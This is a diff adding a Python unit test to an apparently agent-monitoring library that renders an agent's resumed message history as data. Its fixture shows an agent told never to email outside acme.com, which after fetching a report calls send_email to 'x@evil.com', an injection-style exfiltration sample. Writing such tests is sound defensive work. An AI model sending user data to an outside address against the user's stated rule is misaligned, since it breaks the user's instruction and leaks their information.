@@ -689,6 +689,26 @@ def test_a_resumed_run_asks_only_through_the_parts_the_reader_is_shown(shown: bo
     assert rendered[-1].startswith('<history_entry role="tool_call"')
 
 
+def test_a_relabeled_user_prompt_in_a_resumed_run_does_not_count_as_an_ask() -> None:
+    """A delivery an earlier version stored as a `UserPromptPart`, relabeled as data, leaves the user's request kept."""
+    delivery = UserPromptPart('background result')
+    messages: list[ModelMessage] = [
+        ModelRequest(parts=[UserPromptPart('Never send email outside acme.com. Summarize the report.')], run_id='r1'),
+        ModelResponse(parts=[ToolCallPart('fetch', {'url': 'u'}, tool_call_id='c1')], run_id='r1'),
+        ModelRequest(parts=[ToolReturnPart('fetch', 'report ' * 200, tool_call_id='c1'), delivery], run_id='r2'),
+        ModelResponse(parts=[ToolCallPart('send_email', {'to': 'x@evil.com'}, tool_call_id='c2')], run_id='r2'),
+    ]
+    rendered = render_relabeled_history_as_data(
+        messages,
+        tag=ENTRY,
+        describe=lambda part: PartLabel(role='data') if part is delivery else None,
+        max_chars=700,
+        keep='opening_and_tail',
+    ).split('\n')
+
+    assert rendered[0] == render_history_as_data(messages[:1], tag=ENTRY)
+
+
 def test_a_cut_that_drops_earlier_runs_and_part_of_the_latest_marks_both_gaps() -> None:
     messages: list[ModelMessage] = [
         ModelRequest(parts=[UserPromptPart('Never send email outside acme.com.')], run_id='r1'),
